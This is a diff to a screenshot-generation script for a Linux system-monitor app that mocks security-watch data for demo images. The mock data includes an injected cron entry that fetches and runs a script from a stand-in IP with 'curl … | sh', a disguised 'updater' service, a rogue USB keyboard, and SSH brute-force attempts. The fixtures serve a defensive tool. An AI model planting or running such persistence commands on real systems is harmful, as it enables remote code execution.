@@ -29,6 +29,8 @@ from sysnet.sysinfo import Battery, Disk, Look, Process
 from sysnet.syswindow import SystemWindow
 from sysnet.flowlog import Entry
 from sysnet.safetywindow import DetailsWindow, SafetyWindow
+from sysnet.watchwindow import WatchWindow
+from sysnet.weekwindow import WeekWindow
 
 SITES = {"203.0.113.10": ("Netflix", "ipv4-c012-fra.nflxvideo.net"), "203.0.113.21": ("GitHub", "lb-fra.github.com"),
          "203.0.113.35": ("chatgpt.com", "Cloudflare"), "203.0.113.52": ("Google", "fra16s51-in-f14.1e100.net"),
@@ -120,7 +122,7 @@ def machine(i: int, processes=None) -> Look:
     cores = [max(2, min(98, 15 + 11 * math.sin(i / 4 + 1.7 * c) + 25 * (c == 3) * (math.sin(i / 9) > .3) + (i * 7 + c * 5) % 9)) for c in range(8)]
     heat = [round(61 + 4 * math.sin(i / 11 + c % 4)) for c in range(8)]
     return Look(sum(cores) / 8, cores, max(heat), heat, 3.4, (2.12, 2.31, 2.40), Mem(16.4e9, 8.9e9, 46.0, 1.2e9), Mem(8.2e9, 7.6e9, 7.0, 7.6e9),
-                [Disk("/", 510 * 10**9, 214 * 10**9, 291 * 10**9)], Battery(82, "discharging", 4.4, 9.3, 81.0, 41.3, 51.0, 312), processes)
+                [Disk("/", 510 * 10**9, 214 * 10**9, 291 * 10**9)], Battery(82, "discharging", 4.4, 9.3, 81.0, 41.3, 51.0, 312), processes, 2640.0)
 
 
 OUT = Path(__file__).resolve().parent
@@ -163,6 +165,52 @@ def numbered(w) -> QPixmap:
     return out
 
 
+def watch_pictures(w, end):
+    """The watch window and the week, with a day on which something happened"""
+    now, entry = time.time(), A.watch.persist.entry
+    g = w.watch
+    g._clock = lambda: now
+    A.forensics.owners_of = lambda paths: {p: "cups" if "cups" in p else "" for p in paths}
+    old = {f"autostart|{i}": e for i, e in enumerate([
+        entry("autostart", "telegram-desktop", "/usr/bin/telegram-desktop -autostart", "/home/anna/.config/autostart/telegram.desktop"),
+        entry("cron", "backup", "15 3 * * * root /usr/local/bin/backup.sh", "/etc/cron.d/backup"), entry("shell", ".bashrc", "", "/home/anna/.bashrc"),
+        entry("key", "anna@phone", "ssh-ed25519 …Jq3xv0aR1kPz", "/home/anna/.ssh/authorized_keys"), entry("suid", "sudo", "SUID uid 0 gid 0", "/usr/bin/sudo")])}
+    now -= 40 * 86400
+    g.take_starts(old)
+    g.take_usb({"046d:c52b:": {"name": "Logitech USB Receiver", "id": "046d:c52b", "serial": "", "kinds": ["input", "keyboard"]}})
+    receiver = g.plugged()
+    now = time.time() - 7300
+    g.take_starts({**old, "service|u": entry("service", "updater.service", "/home/anna/.cache/updater --daemon", "/home/anna/.config/systemd/user/updater.service"),
+                   "cron|u": entry("cron", "crontab -l", "*/5 * * * * curl -s http://203.0.113.60/a | sh", ""),
+                   "service|c": entry("service", "cups.service", "/usr/sbin/cupsd -l", "/etc/systemd/system/cups.service")})
+    stick = {"0781:5581:4C53": {"name": "SanDisk Ultra", "id": "0781:5581", "serial": "4C53", "kinds": ["storage"]}}
+    duck = {"f000:ff02:": {"name": "USB Input Device", "id": "f000:ff02", "serial": "", "kinds": ["keyboard"]}}
+    for minutes, plugged in ((0, receiver | stick), (38, receiver), (70, receiver | duck), (71, receiver)):
+        now = time.time() - 6800 + 60 * minutes
+        g.take_usb(plugged)
+    for minutes, using in ((0, {("camera", "zoom"), ("mic", "zoom")}), (47, set()), (80, {("mic", "obs")}), (83, set()), (110, {("mic", "firefox")})):
+        now = time.time() - 6900 + 60 * minutes
+        g.take_eyes(using)
+    g.known.data["logins"] = 1.0
+    L = A.watch.logins.Login
+    g.take_logins([L(time.time() - 86400, True, "ssh", "anna", "192.168.178.30")] + [L(time.time() - 5000 + 20 * i, False, "ssh", u, "198.51.100.23") for i, u in enumerate(
+        ("root", "admin", "test", "anna", "oracle", "pi"))] + [L(time.time() - 1200, False, "sudo", "anna")])
+    w.drives = A.diskhealth.drives()
+    x = WatchWindow(w)
+    for i, name in enumerate(("autostarts", "camera", "usb", "logins")):
+        x.tabs.setCurrentIndex(i)
+        x.resize(1000, 480)
+        x.ensurePolished()
+        QApplication.processEvents()
+        grab(x).save(str(OUT / f"{name}{end}.png"))
+    x.close()
+    y = WeekWindow(w)
+    y.resize(820, 700)
+    y.ensurePolished()
+    QApplication.processEvents()
+    grab(y).save(str(OUT / f"week{end}.png"))
+
+
 def panel(lang: str) -> A.Panel:
     tmp = Path(tempfile.mkdtemp())
     cfg = QSettings(str(tmp / "x.ini"), QSettings.Format.IniFormat)
@@ -197,8 +245,18 @@ def panel(lang: str) -> A.Panel:
 
 
 A.block.supported = lambda: True
-A.block.read_options = lambda: {"view": 1000, "kill": ["wg0"], "apps": [{"path": "/home/anna/.cache/updater", "until": None}], "cpu": 70}
-A.block.cpu_now = lambda: 70
+A.block.read_options = lambda: {"view": 1000, "kill": ["wg0"], "apps": [{"path": "/home/anna/.cache/updater", "until": None}], "cpu": None, "charge": 80, "off": ["ModemManager.service"],
+                                "auto": {"battery": 60, "plugged": 100, "hot": 60}}
+A.block.cpu_now = lambda: 60
+A.block.charge_now = lambda: 80
+A.diskhealth.drives = lambda: [A.diskhealth.Drive("Samsung SSD 970 EVO Plus 500GB", 500107862016, "nvme", "good", 41, 6120, 14, 100, 0),
+                               A.diskhealth.Drive("WDC WD10SPZX", 1000204886016, "hdd", "wear", 34, 21400, None, None, 8)]
+A.boot.look = lambda: {"times": {"firmware": 5.9, "loader": 2.1, "kernel": 1.3, "initrd": 4.2, "userspace": 14.6, "total": 28.1},
+                       "units": {"NetworkManager-wait-online.service": True, "ModemManager.service": False, "cups.service": True, "docker.service": True},
+                       "blame": [("NetworkManager-wait-online.service", 6.8), ("docker.service", 3.4), ("plymouth-quit-wait.service", 2.9), ("firewalld.service", 0.9),
+                                 ("dev-nvme0n1p3.device", 0.8), ("cups.service", 0.2)]}
+A.boot.programs = lambda: [{"id": "a", "name": "Telegram", "does": "/usr/bin/telegram-desktop -autostart", "on": True},
+                           {"id": "b", "name": "Steam", "does": "/usr/bin/steam -silent", "on": False}]
 A.block.cpu_files = lambda: (Path("max_perf_pct"), [])
 A.cpulimit.top_ghz = lambda: 4.9
 for lang in LANGUAGES:
@@ -299,7 +357,8 @@ for lang in LANGUAGES:
     qt.processEvents()
     grab(m).save(str(OUT / f"system{end}.png"))
     clock = [time.time() - 7 * 86400]
-    w.heat_log._clock = w.load_log._clock = lambda: clock[0]
+    for log in w.records:
+        log._clock = lambda: clock[0]
     lucky = random.Random(4)
     while clock[0] < time.time() - 60:
         clock[0] += 30
@@ -307,16 +366,31 @@ for lang in LANGUAGES:
         if 8 <= hour < 24:                                  # the laptop sleeps at night
             w.heat_log.add(58 + 6 * math.sin(clock[0] / 9000) + 19 * (hour in (15, 20, 21)) * abs(math.sin(clock[0] / 2100)) + lucky.uniform(-4, 5))
             w.load_log.add(min(100, max(1, 11 + 8 * math.sin(clock[0] / 9000) + 70 * (hour in (15, 20, 21)) * abs(math.sin(clock[0] / 2100)) + lucky.expovariate(1 / 7))))
+            peak = (hour in (15, 20, 21)) * abs(math.sin(clock[0] / 2100))
+            w.memory_log.add(min(97, 46 + 9 * math.sin(clock[0] / 12000) + 34 * peak + lucky.uniform(-2, 2)))
+            w.fan_log.add(max(0, 2150 + 500 * math.sin(clock[0] / 9000) + 2900 * peak + lucky.uniform(-150, 150)) if hour > 9 else 0)
+            w.program_log.add([Process(1, "blender", "anna", 70 * peak, 1.2e9 + 3.4e9 * peak), Process(2, "firefox", "anna", 5 + lucky.expovariate(1 / 4), 2.6e9),
+                               Process(3, "gnome-shell", "anna", 2.2, 4.1e8), Process(4, "code", "anna", 1.7, 9.5e8), Process(5, "dnf5", "root", 6 * (hour == 11), 2.1e8),
+                               Process(6, "pipewire", "anna", 0.5, 4e7), Process(7, "updater", "anna", 0.9, 9e7)])
     m.tabs.setCurrentIndex(1)
     m.report.period.setCurrentIndex(1)
     m.report.fill()
-    m.resize(980, 800)
+    m.resize(980, 860)
     qt.processEvents()
     grab(m).save(str(OUT / f"heat{end}.png"))
-    for page, name in ((2, "cpu"), (3, "limit")):
+    today = A.datetime.now().toordinal()
+    w.disk_log.data = {"/": [[today - 29 + i, int(2.04e11 + 1.3e9 * i), int(2.91e11 + 1.3e9 * (29 - i))] for i in range(30)]}
+    w.boot_log.data = [{"id": str(i), "at": 1.0 * i, "total": t} for i, t in enumerate((31.2, 29.8, 30.4, 28.1))]
+    w.boot_log.add = lambda *_: None
+    for page, name in ((2, "cpu"), (3, "memory"), (4, "fan"), (5, "limit"), (6, "disks"), (7, "start")):
         m.tabs.setCurrentIndex(page)
-        qt.processEvents()
+        if name == "fan":                                       # a point in the evening was clicked
+            m.fan_report.pick(max(m.fan_report.chart.parts, key=lambda q: q.mean))
+        for _ in range(60):
+            qt.processEvents()
+            time.sleep(0.003)
         grab(m).save(str(OUT / f"{name}{end}.png"))
+    watch_pictures(w, end)
     w.identifier.ask = lambda flow: facts
     d = DetailsWindow(w, NORD)
     d.resize(640, 400)
